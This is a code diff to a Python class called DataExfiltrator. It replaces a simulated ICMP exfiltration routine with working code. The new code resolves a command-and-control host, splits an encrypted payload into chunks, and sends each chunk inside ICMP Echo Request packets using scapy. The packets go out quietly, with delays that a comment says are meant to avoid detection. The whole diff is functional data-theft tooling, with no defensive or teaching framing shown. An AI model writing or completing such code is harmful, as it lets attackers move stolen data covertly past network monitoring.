@@ -159,20 +159,45 @@ class DataExfiltrator:
             logger.error(f"DNS exfiltration error: {e}")
 
     async def exfiltrate_via_icmp(self, encrypted_payload: str):
-        """Exfiltrate data via ICMP packets (requires root privileges)."""
+        """
+        Exfiltrate data via ICMP Echo Request packets (requires root/sudo).
+        Data is embedded in the ICMP payload field.
+        """
+        if not SCAPY_AVAILABLE:
+            logger.warning("Scapy not available, cannot perform ICMP exfiltration.")
+            return
+
         try:
-            if not SCAPY_AVAILABLE:
-                logger.warning("Scapy not available, skipping ICMP exfiltration.")
-                return
+            # Resolve target IP from C2 URL
+            target_host = self.c2_url.replace('http://', '').replace('https://', '').split('/')[0]
+            try:
+                target_ip = socket.gethostbyname(target_host)
+            except:
+                target_ip = target_host
+
+            logger.info(f"Starting ICMP exfiltration to {target_ip}...")
+
+            # Split data into manageable chunks for ICMP payload (e.g., 1024 bytes)
+            chunk_size = 1024
+            chunks = [encrypted_payload[i:i+chunk_size] for i in range(0, len(encrypted_payload), chunk_size)]
+
+            for i, chunk in enumerate(chunks):
+                # Craft ICMP Echo Request (type 8)
+                # We use the 'load' field of the Raw layer to store our data
+                packet = scapy.IP(dst=target_ip)/scapy.ICMP(type=8, code=0)/scapy.Raw(load=chunk)
                 
-            # This is a simplified example, real ICMP exfil requires raw sockets
-            # and is OS-dependent. We'll simulate the concept.
-            target_ip = self.c2_url.replace('http://', '').replace('https://', '').split('/')[0]
+                # Send packet (verbose=0 to stay quiet)
+                scapy.send(packet, verbose=0)
+                
+                # Small delay to avoid network congestion and detection
+                await asyncio.sleep(0.2)
+                
+                if (i + 1) % 10 == 0:
+                    logger.debug(f"Sent {i + 1}/{len(chunks)} ICMP chunks")
+
+            logger.info(f"Successfully exfiltrated {len(chunks)} ICMP packets to {target_ip}")
             
-            # In a real scenario, you'd craft ICMP packets with the payload
-            logger.info(f"ICMP exfiltration to {target_ip} would send: {encrypted_payload[:50]}...")
-            
-        except ImportError:
-            logger.warning("Scapy not available, skipping ICMP exfiltration.")
+        except PermissionError:
+            logger.error("ICMP exfiltration failed: Insufficient privileges (requires root/sudo)")
         except Exception as e:
             logger.error(f"ICMP exfiltration error: {e}")
